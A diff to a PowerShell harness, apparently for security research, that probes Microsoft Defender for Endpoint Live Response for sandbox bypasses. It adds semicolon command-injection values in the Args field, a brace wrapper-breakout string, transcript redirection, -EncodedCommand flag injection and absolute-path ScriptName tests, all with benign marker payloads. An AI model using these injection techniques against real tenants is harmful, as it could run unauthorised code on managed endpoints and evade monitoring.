@@ -3,12 +3,12 @@
 .SYNOPSIS
     MDE Live Response -- Ultimate Stress Test (Direct Execution + Sandbox Bypass)
 .DESCRIPTION
-    Production-ready harness: 16 sections, ~170 tests, autonomous Library upload.
+    Production-ready harness: 16 sections, ~176 tests, autonomous Library upload.
       Section 0:  Preflight + auto-upload stubs to MDE Library
       Section 1:  Execution context baseline (3 tests)
       Section 2:  API surface - command type fuzzing (15 tests)
       Section 3:  Args parameter fuzzing (15 tests)
-      Section 4:  Semicolon injection zero-upload chain (10 tests)
+      Section 4:  Semicolon injection zero-upload chain (11 tests + 3 diagnostic)
       Section 5:  Sandbox bypass confirmation (10 tests)
       Section 6:  DLL RE internals (15 tests)
       Section 7:  Advanced Hunting gap (4 tests, graceful skip if no AH token)
@@ -19,7 +19,7 @@
       Section 12: REMOVED (indirect methods out of scope)
       Section 13: Multi-command & chain tests (8 tests)
       Section 14: Expansion targets F61-F68 (8 tests)
-      Section 15: LR/Library deep fuzzing (15 tests)
+      Section 15: LR/Library deep fuzzing (15 tests + 3 wrapper breakout + 6 bypass)
       Section 16: Detection gap analysis (8 tests) — AH + Alerts + on-target logs
 
     OUT OF SCOPE: LSASS, credentials, C2, lateral movement, process injection.
@@ -797,8 +797,98 @@ if ($Script:VehicleScript -and $Script:InjectionVehicle) {
     Run-InjectionTest -Id '4.08_zero_upload_recon' -Mid $MidPrimary `
         -InjectionArgs '; Write-Output "==RECON_START=="; Write-Output "USER=$(whoami)"; Write-Output "HOST=$env:COMPUTERNAME"; Write-Output "LANGMODE=$($ExecutionContext.SessionState.LanguageMode)"; Write-Output "==RECON_END==" #' `
         -ValidatePattern 'RECON_START|RECON_END|system'
+
+    # --- Diagnostic tests: understand WHY semicolon injection fails ---
+
+    # 4.09 — Diagnostic: semicolon in Args — capture FULL error response
+    # Purpose: Get the exact error message/status when semicolon is in Args
+    $testId = '4.09_diag_semi_error'
+    Write-Host "[TEST] $testId ..."
+    Start-Sleep $Script:ExecDelay
+    $injArgs = '; Write-Output DIAG_SEMI=TRUE'
+    $paramArr = @(@{key='ScriptName';value=$Script:InjectionVehicle},@{key='Args';value=$injArgs})
+    $cmd = @{ type = 'RunScript'; params = $paramArr }
+    $submit = Submit-LR -Mid $MidPrimary -Commands @($cmd) -Comment "LR_TEST $testId"
+    if ($submit.Success) {
+        $res = Get-Output -ActionId $submit.Response.id
+        # Also fetch the full machineaction object for detailed error info
+        Ensure-Token
+        try {
+            $fullAction = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$($submit.Response.id)" -Headers $Script:Headers
+            $errorHResult = if ($fullAction.errorHResult) { "ERROR_HRESULT=$($fullAction.errorHResult)" } else { 'NO_HRESULT' }
+            $commandsJson = if ($fullAction.commands) { ($fullAction.commands | ConvertTo-Json -Compress -Depth 5) } else { 'NO_COMMANDS' }
+            $commandsTrunc = $commandsJson.Substring(0, [Math]::Min(500, $commandsJson.Length))
+            $troubleInfo = if ($fullAction.troubleshootInfo) { "TROUBLESHOOT=$($fullAction.troubleshootInfo)" } else { 'NO_TROUBLESHOOT' }
+        } catch {
+            $errorHResult = 'FETCH_FAIL'
+            $commandsTrunc = 'FETCH_FAIL'
+            $troubleInfo = 'FETCH_FAIL'
+        }
+        $diagOutput = "ACTION_STATUS=$($res.Status) $errorHResult COMMANDS=$commandsTrunc $troubleInfo SCRIPT_OUTPUT=$($res.Output.Substring(0, [Math]::Min(500, [Math]::Max(0, $res.Output.Length))))"
+        $Script:Results[$testId] = @{ Status = 'DIAG'; Output = $diagOutput; ActionStatus = $res.Status; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+        Write-Host "  $testId: ACTION=$($res.Status) $errorHResult"
+    } else {
+        # API rejected at submission — this tells us the semicolon is blocked at API level
+        $Script:Results[$testId] = @{ Status = 'API_REJECTED'; Output = "SUBMIT_ERROR=$($submit.Error)"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+        Write-Host "  $testId: API_REJECTED=$($submit.Error.Substring(0, [Math]::Min(200, $submit.Error.Length)))"
+    }
+
+    # 4.10 — Diagnostic: bare_vehicle.ps1 with NORMAL args (no metacharacters)
+    # Purpose: Confirm bare_vehicle.ps1 works at all — isolate whether the issue is the script or the semicolon
+    $testId = '4.10_diag_no_semi'
+    Write-Host "[TEST] $testId ..."
+    Start-Sleep $Script:ExecDelay
+    $paramArr = @(@{key='ScriptName';value=$Script:InjectionVehicle},@{key='Args';value='NORMAL_TEST_VALUE'})
+    $cmd = @{ type = 'RunScript'; params = $paramArr }
+    $submit = Submit-LR -Mid $MidPrimary -Commands @($cmd) -Comment "LR_TEST $testId"
+    if ($submit.Success) {
+        $res = Get-Output -ActionId $submit.Response.id
+        Ensure-Token
+        try {
+            $fullAction = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$($submit.Response.id)" -Headers $Script:Headers
+            $errorHResult = if ($fullAction.errorHResult) { "ERROR_HRESULT=$($fullAction.errorHResult)" } else { 'NO_HRESULT' }
+        } catch { $errorHResult = 'FETCH_FAIL' }
+        $diagOutput = "ACTION_STATUS=$($res.Status) $errorHResult SCRIPT_OUTPUT=$($res.Output.Substring(0, [Math]::Min(500, [Math]::Max(0, $res.Output.Length))))"
+        $Script:Results[$testId] = @{ Status = if ($res.Status -eq 'Succeeded') {'PASS_BASELINE'} else {"DIAG_$($res.Status)"}; Output = $diagOutput; ActionStatus = $res.Status; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+        Write-Host "  $testId: ACTION=$($res.Status) $errorHResult"
+    } else {
+        $Script:Results[$testId] = @{ Status = 'API_REJECTED'; Output = "SUBMIT_ERROR=$($submit.Error)"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+        Write-Host "  $testId: API_REJECTED=$($submit.Error.Substring(0, [Math]::Min(200, $submit.Error.Length)))"
+    }
+
+    # 4.11 — Diagnostic: executor_b64.ps1 with semicolon in Args
+    # Purpose: If executor works with semicolon but bare_vehicle doesn't, the issue is script-specific (param block)
+    # If BOTH fail, the issue is API-level semicolon blocking
+    $testId = '4.11_diag_executor_semi'
+    Write-Host "[TEST] $testId ..."
+    Start-Sleep $Script:ExecDelay
+    $semiArgs = '; Write-Output EXECUTOR_SEMI=TRUE'
+    $paramArr = @(@{key='ScriptName';value=$Script:VehicleScript},@{key='Args';value=$semiArgs})
+    $cmd = @{ type = 'RunScript'; params = $paramArr }
+    $submit = Submit-LR -Mid $MidPrimary -Commands @($cmd) -Comment "LR_TEST $testId"
+    if ($submit.Success) {
+        $res = Get-Output -ActionId $submit.Response.id
+        Ensure-Token
+        try {
+            $fullAction = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$($submit.Response.id)" -Headers $Script:Headers
+            $errorHResult = if ($fullAction.errorHResult) { "ERROR_HRESULT=$($fullAction.errorHResult)" } else { 'NO_HRESULT' }
+        } catch { $errorHResult = 'FETCH_FAIL' }
+        $diagOutput = "ACTION_STATUS=$($res.Status) $errorHResult VEHICLE=$($Script:VehicleScript) SCRIPT_OUTPUT=$($res.Output.Substring(0, [Math]::Min(500, [Math]::Max(0, $res.Output.Length))))"
+        # Determine diagnosis
+        $diagnosis = switch ($res.Status) {
+            'Succeeded' { 'EXECUTOR_ACCEPTS_SEMI' }
+            'Failed'    { 'EXECUTOR_ALSO_FAILS' }
+            default     { "EXECUTOR_$($res.Status)" }
+        }
+        $Script:Results[$testId] = @{ Status = $diagnosis; Output = $diagOutput; ActionStatus = $res.Status; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+        Write-Host "  $testId: DIAGNOSIS=$diagnosis ACTION=$($res.Status)"
+    } else {
+        $Script:Results[$testId] = @{ Status = 'API_REJECTED'; Output = "SUBMIT_ERROR=$($submit.Error) VEHICLE=$($Script:VehicleScript)"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+        Write-Host "  $testId: API_REJECTED (semicolon blocked at API level for executor too)"
+    }
+
 } else {
-    for ($i = 1; $i -le 8; $i++) {
+    for ($i = 1; $i -le 11; $i++) {
         $Script:Results["4.$('{0:D2}' -f $i)_injection"] = @{ Status = 'SKIP_NO_VEHICLE'; Output = 'Requires both VehicleScript and InjectionVehicle'; Timestamp = (Get-Date -Format 'HH:mm:ss') }
     }
 }
@@ -1783,7 +1873,7 @@ Write-Output "USER=$(whoami)"
 }
 
 # ============================================================
-# SECTION 15 — LR/LIBRARY DEEP FUZZING (15 tests)
+# SECTION 15 — LR/LIBRARY DEEP FUZZING (15 tests + 3 wrapper breakout + 6 bypass)
 # ============================================================
 Write-Host ''
 Write-Host '============================================================'
@@ -2158,8 +2248,233 @@ $newest = if ($files) { ($files[0]).LastWriteTime.ToString('yyyy-MM-dd HH:mm') }
 Write-Output "CROSS_SESSION_COUNT=$count OLDEST=$oldest NEWEST=$newest"
 '@
 
+    # 15.21 — Wrapper breakout via brace injection in Args
+    # The wrapper wraps script execution in & { <script_content> }. If Args are appended
+    # after the closing brace, we might break out and execute arbitrary code outside the wrapper block.
+    Run-B64Test -Id '15.21_wrapper_breakout_brace' -Mid $MidPrimary -ValidatePattern 'BREAKOUT|BRACE_TEST' -Code @'
+# This code runs inside executor_b64.ps1 normally.
+# The REAL test is whether the ScriptArgs can break the wrapper's & { } block.
+# We test by checking: did the wrapper's brace structure get disrupted?
+$wmiProc = Get-CimInstance Win32_Process -Filter "ProcessId=$PID" -EA SilentlyContinue
+$cmdLine = if ($wmiProc) { $wmiProc.CommandLine } else { 'UNAVAILABLE' }
+$hasBrace = $cmdLine -match '\& \{' -or $cmdLine -match '\&\{'
+Write-Output "BRACE_TEST=TRUE"
+Write-Output "CMDLINE_HAS_BRACE=$hasBrace"
+Write-Output "CMDLINE_SAMPLE=$($cmdLine.Substring(0, [Math]::Min(500, $cmdLine.Length)))"
+# Also try to detect if we're inside a ScriptBlock wrapper
+$myInv = $MyInvocation
+Write-Output "INVOCATION_CMD=$($myInv.MyCommand.Name)"
+Write-Output "INVOCATION_TYPE=$($myInv.MyCommand.CommandType)"
+'@
+
+    # 15.21b — Actual brace breakout attempt via ScriptArgs
+    Write-Host '[TEST] 15.21b_brace_breakout_args ...'
+    Start-Sleep $Script:ExecDelay
+    $breakoutArgs = '}; Write-Output "WRAPPER_BREAKOUT=TRUE"; & {'
+    $b64Payload = B64 'Write-Output "BREAKOUT_INNER=TRUE"'
+    Run-RunScript -Id '15.21b_brace_breakout_args' -Mid $MidPrimary `
+        -ScriptName $Script:VehicleScript `
+        -ScriptArgs "$b64Payload $breakoutArgs" `
+        -ValidatePattern 'WRAPPER_BREAKOUT|BREAKOUT_INNER'
+
+    # 15.22 — Wrapper transcript redirect via Args injection
+    # The wrapper calls Start-Transcript. Can we inject a -Transcript path via Args
+    # to redirect the transcript to an attacker-controlled location?
+    Write-Host '[TEST] 15.22_wrapper_transcript_redirect ...'
+    Start-Sleep $Script:ExecDelay
+    $redirectArgs = '-Transcript C:\Windows\Temp\hijacked_transcript.txt'
+    $b64Payload = B64 @'
+Write-Output "REDIRECT_TEST=TRUE"
+Write-Output "CWD=$(Get-Location)"
+# Check if a hijacked transcript was created
+$hijacked = Test-Path 'C:\Windows\Temp\hijacked_transcript.txt'
+Write-Output "HIJACKED_TRANSCRIPT_EXISTS=$hijacked"
+if ($hijacked) {
+    $size = (Get-Item 'C:\Windows\Temp\hijacked_transcript.txt').Length
+    Write-Output "HIJACKED_SIZE=$size"
+    # Cleanup
+    Remove-Item 'C:\Windows\Temp\hijacked_transcript.txt' -Force -EA SilentlyContinue
+}
+# Check where the real transcript went
+$trDir = 'C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs'
+$latest = Get-ChildItem $trDir -Filter 'PSScript_Transcript_*.txt' -EA SilentlyContinue | Sort-Object LastWriteTime -Descending | Select-Object -First 1
+Write-Output "LATEST_TRANSCRIPT=$($latest.Name)"
+'@
+    Run-RunScript -Id '15.22_wrapper_transcript_redirect' -Mid $MidPrimary `
+        -ScriptName $Script:VehicleScript `
+        -ScriptArgs "$b64Payload $redirectArgs" `
+        -ValidatePattern 'REDIRECT_TEST'
+
+    # 15.23 — Random Library vehicle: use a non-custom Library script as injection vehicle via Args
+    Write-Host '[TEST] 15.23_random_library_vehicle ...'
+    Start-Sleep $Script:ExecDelay
+    $testId = "15.23_random_library_vehicle"
+    $ourScripts = @("executor_b64.ps1","executor_raw.ps1","executor_cmd.ps1","probe_context.ps1","clm_probe.ps1","diag_raw.ps1","bare_vehicle.ps1")
+    $libUrl = "$BaseUrl/libraryfiles"
+    try {
+        Ensure-Token
+        $libResp = Invoke-RestMethod -Uri $libUrl -Headers $Headers -Method Get
+        $candidates = $libResp | Where-Object { $_.fileName -like "*.ps1" -and $_.fileName -notin $ourScripts } | Select-Object -First 5
+    } catch { $candidates = @() }
+    if ($candidates.Count -gt 0) {
+        $target = $candidates[0].fileName
+        $body = @{
+            Commands = @(@{
+                type = "RunScript"
+                params = @{
+                    scriptName = $target
+                    args = "; Write-Output `"RANDOM_VEHICLE=$target USER=$(whoami)`""
+                }
+            })
+            Comment = "LR_TEST $testId"
+        } | ConvertTo-Json -Depth 5
+        try {
+            $resp = Invoke-WebRequest -Uri "$BaseUrl/machines/$MidPrimary/runliveresponse" -Headers $Headers -Method Post -Body $body -ContentType "application/json" -UseBasicParsing
+            $actionId = ($resp.Content | ConvertFrom-Json).id
+            $maxPoll = 120; $elapsed = 0
+            do { Start-Sleep 10; $elapsed += 10; $s = Invoke-RestMethod -Uri "$BaseUrl/machineactions/$actionId" -Headers $Headers } while ($s.status -notin @('Succeeded','Failed','Cancelled') -and $elapsed -lt $maxPoll)
+            $output = "RANDOM_SCRIPT=$target STATUS=$($s.status)"
+            $Script:Results[$testId] = @{ Status = if($s.status -eq 'Succeeded'){"PASS"}else{"FAIL_$($s.status)"}; Output = $output; Timestamp = (Get-Date -Format "HH:mm:ss") }
+            Write-Host "  $testId`: $output"
+        } catch {
+            $code = $_.Exception.Response.StatusCode.value__
+            $Script:Results[$testId] = @{ Status = "HTTP_$code"; Output = "RANDOM_REJECTED=$code SCRIPT=$target"; Timestamp = (Get-Date -Format "HH:mm:ss") }
+            Write-Host "  $testId`: HTTP=$code TARGET=$target"
+        }
+    } else {
+        $Script:Results[$testId] = @{ Status = "SKIP"; Output = "NO_CANDIDATES"; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        Write-Host "  $testId`: SKIP — no non-custom scripts found"
+    }
+
+    # 15.24 — RunPowerShell with actual payload: test if RunPowerShell type executes a Library script
+    Write-Host '[TEST] 15.24_runpowershell_payload ...'
+    Start-Sleep $Script:ExecDelay
+    $testId = "15.24_runpowershell_payload"
+    Ensure-Token
+    $body = @{
+        Commands = @(@{
+            type = "RunPowerShell"
+            params = @{
+                scriptName = "executor_b64.ps1"
+                args = ""
+            }
+        })
+        Comment = "LR_TEST $testId"
+    } | ConvertTo-Json -Depth 5
+    try {
+        $resp = Invoke-WebRequest -Uri "$BaseUrl/machines/$MidPrimary/runliveresponse" -Headers $Headers -Method Post -Body $body -ContentType "application/json" -UseBasicParsing
+        $actionId = ($resp.Content | ConvertFrom-Json).id
+        $maxPoll = 120; $elapsed = 0
+        do { Start-Sleep 10; $elapsed += 10; $s = Invoke-RestMethod -Uri "$BaseUrl/machineactions/$actionId" -Headers $Headers } while ($s.status -notin @('Succeeded','Failed','Cancelled') -and $elapsed -lt $maxPoll)
+        $output = "RUNPS_TYPE=RunPowerShell STATUS=$($s.status) ID=$actionId"
+        $Script:Results[$testId] = @{ Status = if($s.status -eq 'Succeeded'){"PASS"}else{$s.status}; Output = $output; Timestamp = (Get-Date -Format "HH:mm:ss"); ActionStatus = $s.status }
+        Write-Host "  $testId`: $output"
+    } catch {
+        $code = $_.Exception.Response.StatusCode.value__
+        $Script:Results[$testId] = @{ Status = "HTTP_$code"; Output = "RUNPS_REJECTED=$code"; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        Write-Host "  $testId`: HTTP=$code"
+    }
+
+    # 15.25 — Absolute path ScriptName: try filesystem path instead of Library name
+    Write-Host '[TEST] 15.25_absolute_path_scriptname ...'
+    Start-Sleep $Script:ExecDelay
+    $testId = "15.25_absolute_path_scriptname"
+    Ensure-Token
+    $body = @{
+        Commands = @(@{
+            type = "RunScript"
+            params = @{
+                scriptName = "C:\Windows\System32\WindowsPowerShell\v1.0\Modules\Microsoft.PowerShell.Utility\Microsoft.PowerShell.Utility.psd1"
+            }
+        })
+        Comment = "LR_TEST $testId"
+    } | ConvertTo-Json -Depth 5
+    try {
+        $resp = Invoke-WebRequest -Uri "$BaseUrl/machines/$MidPrimary/runliveresponse" -Headers $Headers -Method Post -Body $body -ContentType "application/json" -UseBasicParsing
+        $code = $resp.StatusCode
+    } catch { $code = $_.Exception.Response.StatusCode.value__ }
+    $Script:Results[$testId] = @{ Status = "HTTP_$code"; Output = "ABS_PATH=$code"; Timestamp = (Get-Date -Format "HH:mm:ss") }
+    Write-Host "  $testId`: HTTP=$code (201=absolute path accepted, 400=blocked)"
+
+    # 15.26 — Args -EncodedCommand flag: attempt scriptless execution via powershell.exe flag injection
+    Write-Host '[TEST] 15.26_args_encoded_command ...'
+    Start-Sleep $Script:ExecDelay
+    $testId = "15.26_args_encoded_command"
+    $cmd = "Write-Output 'ENCODED_CMD_EXEC=TRUE'"
+    $encCmd = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($cmd))
+    Ensure-Token
+    $body = @{
+        Commands = @(@{
+            type = "RunScript"
+            params = @{
+                scriptName = "bare_vehicle.ps1"
+                args = "-EncodedCommand $encCmd"
+            }
+        })
+        Comment = "LR_TEST $testId"
+    } | ConvertTo-Json -Depth 5
+    try {
+        $resp = Invoke-WebRequest -Uri "$BaseUrl/machines/$MidPrimary/runliveresponse" -Headers $Headers -Method Post -Body $body -ContentType "application/json" -UseBasicParsing
+        $actionId = ($resp.Content | ConvertFrom-Json).id
+        $maxPoll = 120; $elapsed = 0
+        do { Start-Sleep 10; $elapsed += 10; $s = Invoke-RestMethod -Uri "$BaseUrl/machineactions/$actionId" -Headers $Headers } while ($s.status -notin @('Succeeded','Failed','Cancelled') -and $elapsed -lt $maxPoll)
+        try {
+            $dl = Invoke-RestMethod -Uri "$BaseUrl/machineactions/$actionId/GetLiveResponseResultDownloadLink(index=0)" -Headers $Headers
+            $raw = (New-Object Net.WebClient).DownloadString($dl.value)
+            $output = "ENCODED_STATUS=$($s.status) OUTPUT=$($raw.Substring(0, [Math]::Min(150, $raw.Length)))"
+        } catch { $output = "ENCODED_STATUS=$($s.status) NO_OUTPUT" }
+        $Script:Results[$testId] = @{ Status = if($s.status -eq 'Succeeded'){"PASS"}else{$s.status}; Output = $output; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        Write-Host "  $testId`: $output"
+    } catch {
+        $code = $_.Exception.Response.StatusCode.value__
+        $Script:Results[$testId] = @{ Status = "HTTP_$code"; Output = "ENCODED_REJECTED=$code"; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        Write-Host "  $testId`: HTTP=$code"
+    }
+
+    # 15.27 — Param block injection: semicolon injection via Args on a script with param() block
+    Write-Host '[TEST] 15.27_param_block_injection ...'
+    Start-Sleep $Script:ExecDelay
+    $testId = "15.27_param_block_injection"
+    $injPayload = "dGVzdA==; Write-Output `"PARAM_INJECT=TRUE USER=$(whoami)`""
+    Ensure-Token
+    $body = @{
+        Commands = @(@{
+            type = "RunScript"
+            params = @{
+                scriptName = "executor_b64.ps1"
+                args = $injPayload
+            }
+        })
+        Comment = "LR_TEST $testId"
+    } | ConvertTo-Json -Depth 5
+    try {
+        $resp = Invoke-WebRequest -Uri "$BaseUrl/machines/$MidPrimary/runliveresponse" -Headers $Headers -Method Post -Body $body -ContentType "application/json" -UseBasicParsing
+        $actionId = ($resp.Content | ConvertFrom-Json).id
+        $maxPoll = 120; $elapsed = 0
+        do { Start-Sleep 10; $elapsed += 10; $s = Invoke-RestMethod -Uri "$BaseUrl/machineactions/$actionId" -Headers $Headers } while ($s.status -notin @('Succeeded','Failed','Cancelled') -and $elapsed -lt $maxPoll)
+        try {
+            $dl = Invoke-RestMethod -Uri "$BaseUrl/machineactions/$actionId/GetLiveResponseResultDownloadLink(index=0)" -Headers $Headers
+            $raw = (New-Object Net.WebClient).DownloadString($dl.value)
+            $output = "PARAM_STATUS=$($s.status) OUTPUT=$($raw.Substring(0, [Math]::Min(150, $raw.Length)))"
+        } catch { $output = "PARAM_STATUS=$($s.status) NO_OUTPUT" }
+        $Script:Results[$testId] = @{ Status = if($output -match 'PARAM_INJECT'){"PASS"}else{"FAIL_$($s.status)"}; Output = $output; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        Write-Host "  $testId`: $output"
+    } catch {
+        $code = $_.Exception.Response.StatusCode.value__
+        $Script:Results[$testId] = @{ Status = "HTTP_$code"; Output = "PARAM_REJECTED=$code"; Timestamp = (Get-Date -Format "HH:mm:ss") }
+        Write-Host "  $testId`: HTTP=$code"
+    }
+
+    # 15.28 — Comment field on target: check if API Comment content reaches target machine environment
+    Write-Host '[TEST] 15.28_comment_on_target ...'
+    Start-Sleep $Script:ExecDelay
+    Run-B64Test -Id '15.28_comment_on_target' -Mid $MidPrimary -ValidatePattern 'COMMENT_PROBE' -Code @'
+Write-Output "COMMENT_PROBE=TRUE"
+Get-ChildItem Env: | Where-Object { $_.Value -match 'COMMENT' } | ForEach-Object { Write-Output "ENV_COMMENT=$($_.Name)=$($_.Value)" }
+'@
+
 } else {
-    for ($i = 1; $i -le 20; $i++) { $Script:Results["15.$('{0:D2}' -f $i)_lr_fuzz"] = @{ Status = 'SKIP_NO_VEHICLE'; Timestamp = (Get-Date -Format 'HH:mm:ss') } }
+    for ($i = 1; $i -le 28; $i++) { $Script:Results["15.$('{0:D2}' -f $i)_lr_fuzz"] = @{ Status = 'SKIP_NO_VEHICLE'; Timestamp = (Get-Date -Format 'HH:mm:ss') } }
 }
 
 # ============================================================
@@ -2503,8 +2818,14 @@ if ($Script:Results['15.08_param_command'].Status -match 'ACCEPTED') { Write-Hos
 if ($Script:Results['15.09_param_code'].Status -match 'ACCEPTED') { Write-Host '  [NEW]      Undocumented Code param key accepted by API' }
 if ($Script:Results['15.10_run_powershell'].Status -match 'ACCEPTED') { Write-Host '  [CRITICAL] RunPowerShell command type accepted! (from $metadata enum)' }
 if ($Script:Results['15.13_profile_writable'].Output -match 'PROFILE_WRITABLE=True') { Write-Host '  [HIGH]     PS Profile paths writable as SYSTEM - persistence vector' }
+if ($Script:Results['15.23_random_library_vehicle'].Status -match 'PASS') { Write-Host '  [HIGH]     Random Library script usable as Args injection vehicle' }
+if ($Script:Results['15.24_runpowershell_payload'].Status -match 'PASS') { Write-Host '  [CRITICAL] RunPowerShell type executes Library scripts!' }
+if ($Script:Results['15.25_absolute_path_scriptname'].Output -match 'ABS_PATH=201') { Write-Host '  [CRITICAL] Absolute filesystem path accepted as ScriptName!' }
+if ($Script:Results['15.26_args_encoded_command'].Status -match 'PASS') { Write-Host '  [CRITICAL] -EncodedCommand flag injection via Args succeeded!' }
+if ($Script:Results['15.27_param_block_injection'].Status -match 'PASS') { Write-Host '  [HIGH]     Param block script vulnerable to semicolon injection via Args' }
+if ($Script:Results['15.28_comment_on_target'].Status -match 'PASS') { Write-Host '  [INFO]     Comment field probe reached target' }
 $s15Passed = ($Script:Results.Keys | Where-Object { $_ -match '^15\.' -and $Script:Results[$_].Status -match 'PASS|ACCEPTED' }).Count
-Write-Host "  [S15]      $s15Passed/15 LR/Library fuzz tests passed (Section 15)"
+Write-Host "  [S15]      $s15Passed/24 LR/Library fuzz tests passed (Section 15)"
 # Section 16 detection gap findings
 if ($Script:Results['16.08_detection_ratio'].Output -match 'DETECTION_RATIO_PCT=([0-9.]+)%') {
     $finalRatio = $Matches[1]
